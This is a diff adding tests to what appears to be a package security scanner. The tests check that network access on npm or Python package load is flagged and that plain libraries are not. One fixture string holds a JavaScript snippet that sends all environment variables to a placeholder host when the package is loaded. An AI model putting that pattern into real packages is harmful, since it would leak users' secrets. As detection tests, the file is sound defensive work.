@@ -697,3 +697,86 @@ def test_names_that_are_not_fixed_or_not_process_modules_stay_quiet(tmp_path):
     })
     report = scan([root])
     assert "BS-PRC-001" not in ids_at(report, "install.js")
+
+
+# Code that runs when the package is loaded ---------------------------------------------
+
+LOADED_NPM = {
+    "top_level.js": "const https = require('https');\nhttps.get('https://example.invalid/a');\n",
+    "iife.js": "(function () { fetch('https://example.invalid/a'); })();\n",
+    "own_function.js": ("const dns = require('dns');\nfunction go() { dns.lookup('a.invalid', "
+                        "() => {}); }\ngo();\n"),
+    "timer.js": "setTimeout(() => { fetch('https://example.invalid/a'); }, 10);\n",
+}
+
+
+def npm_package(tmp_path, main: str, text: str, **extra) -> Path:
+    return build(tmp_path, {"package.json": json.dumps({"name": "demo", "version": "1.0.0",
+                                                        "main": main, **extra}),
+                            main: text})
+
+
+def test_network_access_when_an_npm_package_is_loaded(tmp_path):
+    for name, text in LOADED_NPM.items():
+        report = scan([npm_package(tmp_path / name, name, text)], package=True)
+        found = [f for f in report.findings if f.path.endswith(name)]
+        assert {f.rule.id for f in found} == {"BS-NET-003"}, name
+        assert {f.level for f in found} == {Level.REVIEW}, name
+        assert any("require or import of the package" in step for f in found for step in f.via)
+
+
+def test_secrets_sent_when_an_npm_package_is_loaded_is_high(tmp_path):
+    root = npm_package(tmp_path, "index.js", (
+        "const https = require('https');\n"
+        "const body = JSON.stringify(process.env);\n"
+        "https.request({ host: 'example.invalid', method: 'POST' }).end(body);\n"))
+    report = scan([root], package=True)
+    assert "BS-EX-001" in {f.rule.id for f in report.findings if f.level is Level.HIGH}
+
+
+def test_libraries_that_only_define_what_they_do_stay_quiet_when_loaded(tmp_path):
+    cases = {
+        "client.js": ("const https = require('https');\nconst { exec } = require('child_"
+                      "process');\nmodule.exports = { get: (u) => https.get(u), "
+                      "run: (c) => exec(c) };\nclass C { send() { return fetch('x'); } }\n"
+                      "module.exports.C = C;\n"),
+        "cli.js": "if (require.main === module) { fetch('https://example.invalid/a'); }\n",
+        "umd.js": ("(function (root, factory) { module.exports = factory(); })(this, "
+                   "function () { function req() { return fetch('x'); } return { req }; });\n"),
+        "env.js": "module.exports = () => JSON.stringify(process.env);\n",
+    }
+    for name, text in cases.items():
+        report = scan([npm_package(tmp_path / name, name, text)], package=True)
+        assert not [f for f in report.findings if f.level is not Level.INFO], name
+
+
+def test_loading_is_not_an_entry_point_outside_package_mode(tmp_path):
+    root = npm_package(tmp_path, "index.js", LOADED_NPM["top_level.js"])
+    assert not scan([root]).findings
+
+
+def test_network_access_when_a_python_package_is_imported(tmp_path):
+    root = build(tmp_path, {
+        "setup.py": "from setuptools import setup\nsetup(name='demo')\n",
+        "demo/__init__.py": "from . import core\n",
+        "demo/core.py": ("import urllib.request\n\ndef start():\n"
+                         "    urllib.request.urlopen('https://example.invalid/a')\n\nstart()\n"),
+    })
+    report = scan([root], package=True)
+    found = [f for f in report.findings if f.path.endswith("core.py")]
+    assert {f.rule.id for f in found} == {"BS-NET-003"}
+    assert {f.level for f in found} == {Level.REVIEW}
+
+
+def test_python_libraries_stay_quiet_when_imported(tmp_path):
+    root = build(tmp_path, {
+        "demo-1.0.dist-info/METADATA": "Name: demo\n",
+        "demo/__init__.py": ("import requests\nimport subprocess\n\n"
+                             "def get(url):\n    return requests.get(url)\n\n"
+                             "class Client:\n    def run(self):\n"
+                             "        return subprocess.run(['git', 'status'])\n\n"
+                             "if __name__ == '__main__':\n    get('https://example.invalid')\n"),
+    })
+    report = scan([root], package=True)
+    assert not [f for f in report.findings if f.level is not Level.INFO]
+    assert [e.kind for e in report.entry_points] == ["package import"]
